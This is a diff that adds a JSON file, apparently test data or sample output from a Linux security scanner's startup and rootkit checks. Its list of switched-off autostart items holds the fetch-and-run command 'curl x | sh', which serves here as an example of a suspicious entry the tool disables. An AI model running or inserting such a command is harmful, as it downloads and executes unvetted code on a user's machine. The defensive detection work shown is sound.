@@ -1,0 +1,37 @@
+{
+  "ok": true,
+  "rows": [
+    {
+      "group": "startup",
+      "id": "35cf09e0f5f5",
+      "title": "Updater (updater.desktop)",
+      "state": "warn",
+      "detail": "Its program sits in a hidden folder; added in the last 3 days. autostart: /home/user/.config/autostart/updater.desktop",
+      "action": "startup-off-35cf09e0f5f5"
+    },
+    {
+      "group": "rootkit",
+      "id": "rootkit",
+      "title": "Monthly rootkit check",
+      "state": "info",
+      "detail": "Hasn't run yet. It runs once a month on mains power (oysterav-rootkit.timer), or run one from Check for rootkits.",
+      "action": ""
+    }
+  ],
+  "counts": {
+    "warn": 1,
+    "info": 1
+  },
+  "startup_total": 1,
+  "process_total": 0,
+  "scanned": 0,
+  "switched_off": [
+    {
+      "id": "50a6234cf2d4",
+      "source": "/home/user/.config/autostart/old.desktop",
+      "kind": "autostart",
+      "name": "Old helper (old.desktop)",
+      "command": "curl x | sh"
+    }
+  ]
+}
